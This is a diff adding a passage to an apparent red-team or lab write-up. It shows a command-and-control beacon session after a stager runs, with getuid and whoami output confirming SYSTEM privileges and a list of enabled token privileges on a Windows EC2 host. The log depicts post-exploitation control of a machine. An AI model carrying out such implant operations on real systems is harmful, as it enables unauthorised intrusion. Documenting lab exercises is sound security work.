@@ -419,5 +419,68 @@ Finished
 
 Then ill run the stager
 
+![](Pasted%20image%2020261231235910.png)
 
+```python
+[31/12 23:59:21] ethan [77024540] beacon > getuid
+[31/12 23:59:21] [*] Task: get username of current token
+[31/12 23:59:22] [*] Agent called server, sent [12 bytes]
+[31/12 23:59:23] [+] You are 'NT AUTHORITY\SYSTEM' (elevated)
+
++--- Task [77024540] closed ----------------------------------------------------------+
+
+[31/12 23:59:26] ethan [bc8bad4f] beacon > whoami
+[31/12 23:59:26] [*] BOF implementation: whoami /all
+[31/12 23:59:29] [*] Agent called server, sent [6.56 Kb]
+[31/12 23:59:29] [+] BOF output
+
+UserName		SID
+====================== ====================================
+WORKGROUP\EC2AMAZ-KQH42LS$	S-1-5-18
+
+
+GROUP INFORMATION                                 Type                     SID                                          Attributes               
+================================================= ===================== ============================================= ==================================================
+BUILTIN\Administrators                            Alias                    S-1-5-32-544                                  Enabled by default, Enabled group, Group owner, 
+Everyone                                          Well-known group         S-1-1-0                                       Mandatory group, Enabled by default, Enabled group, 
+NT AUTHORITY\Authenticated Users                  Well-known group         S-1-5-11                                      Mandatory group, Enabled by default, Enabled group, 
+Mandatory Label\System Mandatory Level            Label                    S-1-16-16384                                  Mandatory group, Enabled by default, Enabled group, 
+
+
+Privilege Name                Description                                       State                         
+============================= ================================================= ===========================
+SeAssignPrimaryTokenPrivilege Replace a process level token                     Disabled                      
+SeLockMemoryPrivilege         Lock pages in memory                              Enabled                       
+SeIncreaseQuotaPrivilege      Adjust memory quotas for a process                Disabled                      
+SeTcbPrivilege                Act as part of the operating system               Enabled                       
+SeSecurityPrivilege           Manage auditing and security log                  Disabled                      
+SeTakeOwnershipPrivilege      Take ownership of files or other objects          Disabled                      
+SeLoadDriverPrivilege         Load and unload device drivers                    Disabled                      
+SeSystemProfilePrivilege      Profile system performance                        Enabled                       
+SeSystemtimePrivilege         Change the system time                            Disabled                      
+SeProfileSingleProcessPrivilegeProfile single process                            Enabled                       
+SeIncreaseBasePriorityPrivilegeIncrease scheduling priority                      Enabled                       
+SeCreatePagefilePrivilege     Create a pagefile                                 Enabled                       
+SeCreatePermanentPrivilege    Create permanent shared objects                   Enabled                       
+SeBackupPrivilege             Back up files and directories                     Disabled                      
+SeRestorePrivilege            Restore files and directories                     Disabled                      
+SeShutdownPrivilege           Shut down the system                              Disabled                      
+SeDebugPrivilege              Debug programs                                    Enabled                       
+SeAuditPrivilege              Generate security audits                          Enabled                       
+SeSystemEnvironmentPrivilege  Modify firmware environment values                Disabled                      
+SeChangeNotifyPrivilege       Bypass traverse checking                          Enabled                       
+SeUndockPrivilege             Remove computer from docking station              Disabled                      
+SeManageVolumePrivilege       Perform volume maintenance tasks                  Disabled                      
+SeImpersonatePrivilege        Impersonate a client after authentication         Enabled                       
+SeCreateGlobalPrivilege       Create global objects                             Enabled                       
+SeIncreaseWorkingSetPrivilege Increase a process working set                    Enabled                       
+SeTimeZonePrivilege           Change the time zone                              Enabled                       
+SeCreateSymbolicLinkPrivilege Create symbolic links                             Enabled                       
+SeDelegateSessionUserImpersonatePrivilegeObtain an impersonation token for another user in the same sessionEnabled
+[31/12 23:59:29] [+] BOF finished
+
++--- Task [bc8bad4f] closed ----------------------------------------------------------+
+```
+
+I am now running as SYSTEM 
 
